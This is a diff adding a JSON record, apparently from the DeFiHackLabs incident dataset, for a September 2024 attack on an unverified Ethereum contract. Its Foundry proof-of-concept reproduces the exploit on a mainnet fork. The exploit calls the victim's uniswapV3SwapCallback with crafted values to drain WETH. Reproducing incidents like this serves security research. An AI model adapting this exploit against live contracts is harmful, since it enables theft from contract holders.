@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240901_unverifieda8",
+  "slug": "unverifieda89f_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "unverified_a89f",
+  "attack_date": "2024-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\naddress constant attacker = 0xfe51ffcd2af4748d77130646988F966733583dc1;\naddress constant addr1 = 0xb3094734FE249A7b0110dC12D66F6C404aDA28Cb;\naddress constant weth = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\n\n// @KeyInfo - Total Lost : $1.5k\n// Attacker : https://etherscan.io/address/0xfe51ffcd2af4748d77130646988f966733583dc1\n// Attack Contract : https://etherscan.io/address/0xa826dacf14a462bca2a6e4de4c27f20ed7b43b1d\n// Vulnerable Contract : https://etherscan.io/address/0xb3094734fe249a7b0110dc12d66f6c404ada28cb\n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x83c71a83656b0fecfa860e76a9becf738930b3f1b2510c7d0339ab585090a82d\n// Similar Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xf93db4cdee0ed2af06067a9c953ebc62dd17f70be37961636c42d698cc23e932\n\n// @Info\n// Vulnerable Contract Code : \n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1831637553415610877\n// Twitter Guy : https://x.com/TenArmorAlert/status/1831637553415610877\n// Hacking God : N/A\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20683453-1);\n    }\n    \n    function testPoC() public {\n\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        attC.attack();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of address(attC)\", IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2).balanceOf(address(attC)), 18);\n    }\n}\n\n// 0xA826daCf14a462bca2A6e4de4c27F20ED7B43B1D\ncontract AttackerC {\n    function attack() public {\n        // call addr1.uniswapV3SwapCallback(3600e14, -86965571293199577, abi.encodePacked(uint256(0)))\n        bytes memory data = abi.encodePacked(uint8(0), uint256(0));\n        (bool ok, ) = addr1.call(\n            abi.encodeWithSelector(\n                bytes4(keccak256(\"uniswapV3SwapCallback(int256,int256,bytes)\")),\n                int256(360000000000000000),\n                int256(-86965571293199577),\n                data\n            )\n        );\n    }\n\n    function token0() external pure returns (address) {\n        return weth;\n    }\n\n    function fallback() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-09/unverified_a89f_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1831637553415610877"
+    ]
+  }
+}
